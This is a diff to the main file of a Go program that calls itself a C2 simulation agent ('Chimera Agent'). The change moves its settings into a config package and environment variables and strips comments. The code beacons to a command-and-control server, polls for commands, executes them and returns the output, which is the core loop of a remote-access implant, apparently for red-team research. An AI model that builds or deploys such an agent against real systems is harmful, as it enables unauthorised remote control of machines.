@@ -1,12 +1,3 @@
-// Chimera Agent — Lightweight Go-based C2 simulation agent.
-//
-// The agent runs a beacon loop that periodically checks in with the
-// C2 server using steganographic PNG images. It polls for pending
-// commands, executes them, and sends results back.
-//
-// Usage:
-//
-//	go run . -server http://127.0.0.1:8443 -interval 5s
 package main
 
 import (
@@ -25,44 +16,58 @@ import (
 	"time"
 
 	"chimera-agent/client"
+	agentconfig "chimera-agent/config"
 )
 
 func main() {
-	serverURL := flag.String("server", "http://127.0.0.1:8443", "C2 server URL")
-	interval := flag.Duration("interval", 5*time.Second, "Beacon interval")
-	keyHex := flag.String("key", "", "AES-256 key in hex (64 chars). If empty, uses a default dev key.")
+	serverURL := flag.String("server", "", "C2 server URL (overrides CHIMERA_SERVER)")
+	interval := flag.Duration("interval", 0, "Beacon interval (overrides CHIMERA_INTERVAL)")
+	keyHex := flag.String("key", "", "AES-256 key in hex (overrides CHIMERA_KEY)")
 	flag.Parse()
 
-	// Resolve key
-	var key []byte
+	cfg, err := agentconfig.Load()
+	if err != nil {
+		if *keyHex == "" {
+			log.Fatalf("FATAL: %v", err)
+		}
+		key, decErr := hex.DecodeString(*keyHex)
+		if decErr != nil || len(key) != 32 {
+			log.Fatal("FATAL: invalid key — must be 64 hex characters (32 bytes)")
+		}
+		cfg = &agentconfig.Config{
+			ServerURL: "http://127.0.0.1:8443",
+			Key:       key,
+			Interval:  5 * time.Second,
+		}
+	}
+
+	if *serverURL != "" {
+		cfg.ServerURL = *serverURL
+	}
+	if *interval > 0 {
+		cfg.Interval = *interval
+	}
 	if *keyHex != "" {
-		var err error
-		key, err = hex.DecodeString(*keyHex)
+		key, err := hex.DecodeString(*keyHex)
 		if err != nil || len(key) != 32 {
-			log.Fatal("Invalid key: must be 64 hex characters (32 bytes)")
+			log.Fatal("FATAL: invalid -key flag — must be 64 hex characters (32 bytes)")
 		}
-	} else {
-		// Default development key (NOT secure — for research/demo only)
-		key = []byte("ChimeraDefaultKey!32bytesLong!!")
-		if len(key) != 32 {
-			log.Fatal("Default key length mismatch")
-		}
+		cfg.Key = key
 	}
 
 	hostname, _ := os.Hostname()
 	agentID := fmt.Sprintf("agent-%s-%d", hostname, os.Getpid())
 
 	c := client.New(client.Config{
-		ServerURL:   *serverURL,
+		ServerURL:   cfg.ServerURL,
 		AgentID:     agentID,
-		Key:         key,
-		BeaconSleep: *interval,
+		Key:         cfg.Key,
+		BeaconSleep: cfg.Interval,
 	})
 
 	ctx, cancel := context.WithCancel(context.Background())
 	defer cancel()
 
-	// Handle graceful shutdown
 	sigCh := make(chan os.Signal, 1)
 	signal.Notify(sigCh, syscall.SIGINT, syscall.SIGTERM)
 	go func() {
@@ -73,24 +78,22 @@ func main() {
 
 	log.Printf("[*] Chimera Agent starting")
 	log.Printf("[*] ID       : %s", agentID)
-	log.Printf("[*] Server   : %s", *serverURL)
-	log.Printf("[*] Interval : %s", *interval)
+	log.Printf("[*] Server   : %s", cfg.ServerURL)
+	log.Printf("[*] Interval : %s", cfg.Interval)
 	log.Printf("[*] OS       : %s/%s", runtime.GOOS, runtime.GOARCH)
 
 	var wg sync.WaitGroup
 
-	// Beacon goroutine
 	wg.Add(1)
 	go func() {
 		defer wg.Done()
-		beaconLoop(ctx, c, hostname, *interval)
+		beaconLoop(ctx, c, hostname, cfg.Interval)
 	}()
 
-	// Task polling goroutine
 	wg.Add(1)
 	go func() {
 		defer wg.Done()
-		taskLoop(ctx, c, *interval)
+		taskLoop(ctx, c, cfg.Interval)
 	}()
 
 	wg.Wait()
@@ -102,7 +105,6 @@ func beaconLoop(ctx context.Context, c *client.Client, hostname string, interval
 	ticker := time.NewTicker(interval)
 	defer ticker.Stop()
 
-	// Initial beacon
 	if err := c.Beacon(hostname, osInfo); err != nil {
 		log.Printf("[!] Beacon error: %v", err)
 	} else {
@@ -138,15 +140,13 @@ func taskLoop(ctx context.Context, c *client.Client, interval time.Duration) {
 				continue
 			}
 			if task == nil {
-				continue // no pending task
+				continue
 			}
 
 			log.Printf("[+] Received task #%d: %s", task.CmdID, task.Command)
 
-			// Execute the command
 			output := executeCommand(ctx, task.Command)
 
-			// Send result back
 			if err := c.SendResult(task.CmdID, output); err != nil {
 				log.Printf("[!] Result send error: %v", err)
 			} else {
